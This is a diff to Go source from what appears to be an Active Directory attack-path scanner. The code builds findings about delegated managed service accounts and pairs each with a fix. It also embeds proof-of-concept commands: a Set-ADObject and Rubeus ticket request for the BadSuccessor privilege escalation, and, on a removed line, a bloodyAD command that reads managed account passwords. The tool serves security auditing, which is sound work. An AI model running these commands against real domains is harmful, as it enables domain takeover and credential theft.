@@ -39,7 +39,7 @@ func fdEmitDMSAEdges(data *model.ScanData, domainID, domainFQDN string, ops fdGr
 			if g.ObjectKind == "dmsa" {
 				what = fmt.Sprintf("%s on dMSA %s lets it rewrite the dMSA's migration link", g.Right, g.ObjectDN)
 				poc = cmdf("Set-ADObject '%s' -Replace @{'msDS-ManagedAccountPrecededByLink'='<Domain Admin DN>';'msDS-DelegatedMSAState'=2}\n"+
-					"Rubeus.exe asktgs /targetuser:<dmsa>$ /service:krbtgt/%s /dmsa /opsec /ptt /nowrap /ticket:<TGT of a password reader>", dnArg(g.ObjectDN), dom)
+					"Rubeus.exe asktgs '/targetuser:<dmsa>$' /service:krbtgt/%s /dmsa /opsec /ptt /nowrap /ticket:<TGT of a password reader>", dnArg(g.ObjectDN), dom)
 			}
 			proof := fmt.Sprintf("BadSuccessor: %s; a Windows Server 2025 DC is not confirmed patched for CVE-2025-53779 and a KDS root key exists (%s), so the dMSA can inherit any account's privileges", what, r.KDSEvidence)
 			ops.edge(src, domainID, "BadSuccessor", true, false, proof, poc,
@@ -55,7 +55,7 @@ func fdEmitDMSAEdges(data *model.ScanData, domainID, domainFQDN string, ops fdGr
 		for _, sid := range d.PrincipalsAllowedToRetrieve {
 			ops.edge(ops.principal(sid, ""), id, "ReadGMSAPassword", true, false,
 				"msDS-GroupMSAMembership of the dMSA allows password retrieval",
-				cmdf("bloodyAD get object '%s' --attr msDS-ManagedPassword", d.SAMAccountName),
+				"",
 				"Tighten PrincipalsAllowedToRetrieveManagedPassword on the dMSA")
 		}
 	}
